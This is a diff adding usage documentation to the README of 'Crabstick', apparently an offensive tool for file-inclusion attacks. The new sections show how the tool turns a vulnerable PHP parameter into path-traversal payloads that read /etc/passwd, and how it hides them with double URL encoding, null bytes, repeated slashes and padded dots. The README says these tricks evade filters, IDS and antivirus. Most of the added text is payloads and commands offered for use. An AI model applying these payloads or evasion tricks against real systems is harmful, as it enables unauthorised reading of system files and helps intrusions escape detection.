@@ -53,4 +53,70 @@ $ python crabstick.py --url="www.example.com/vuln.php?temp=puppy.png" --cookies=
 --cookies="<name 1>=<value 1>; <name n>=<value n>"
 ```
 
+## URL-encoding 
+Crabsticks can encode payloads in different ways 
+### No-encoding
+URL is sent with no encoding.
+### Single-encoding
+URL is encoded using a URL encoder.
+### Double-URL-encoding 
+URL is double encoded using a URL encoder. This can be used to bypass many filters. 
 
+Crabsticks does all of this by default. 
+``` 
+$ python3 crabstick.py --url="www.example.com/vuln.php?temp=puppy.png"
+```
+This command will generate many, payloads and one will look like this 
+```
+www.example.com/vuln.php?temp=../../../etc/passwd%00 -------> 
+www.example.com%252Fvuln.php%253Ftemp%253D..%252F..%252F..%252Fetc%252Fpasswd%252500
+```
+This is the payload double URL encoded with a null byte injection. 
+
+You can try this your self here;
+
+https://meyerweb.com/eric/tools/dencoder/
+
+## Slashes 
+### Double Slash
+Double slash will replace one slash with two. This again can defeat default some regular expressions used to detect Local/Remote file inclusions. 
+```
+www.example.com/vuln.php?temp=../../../etc/passwd%00 -------> 
+www.example.com/vuln.php?temp=..//..//..//etc//passwd%00
+```
+### Mega Slash 
+Mega slash is a used to one up the double slash. This replaces, one slash with 10 slashes. Some IDS's, AV's etc can detect double slashes but will not notice the mega slash technique. 
+```
+www.example.com/vuln.php?temp=../../../etc/passwd%00 -------> 
+www.example.com/vuln.php?temp=..//////////..///////////..///////////etc///////////passwd%00
+```
+To do any of these techniques just do the following
+```
+$ python3 crabstick.py --url="www.example.com/vuln.php?temp=puppy.png"
+```
+Crabsticks doese all this by default. 
+
+## Dot's 
+The number of dot's can be changes as well as the number of slashes ("read above") to evade filters. Consider the following example. 
+
+```
+www.example.com/vuln.php?temp=../../../etc/passwd%00 -------> 
+www.example.com/vuln.php?temp=..../..../..../etc/passwd%00
+```
+
+Again Crabstick does all of this by default. 
+```
+$ python3 crabstick.py --url="www.example.com/vuln.php?temp=puppy.png"
+```
+
+
+***
+
+In the end a Crabstick pay load can look very strange. 
+```
+www.example.com/vuln.php?temp=../../../etc/passwd
+```
+-------> 
+```
+www.example.com/vuln.php?temp=..........%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F..........%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F..........%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2Fetc%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2Fpasswd%2500
+```
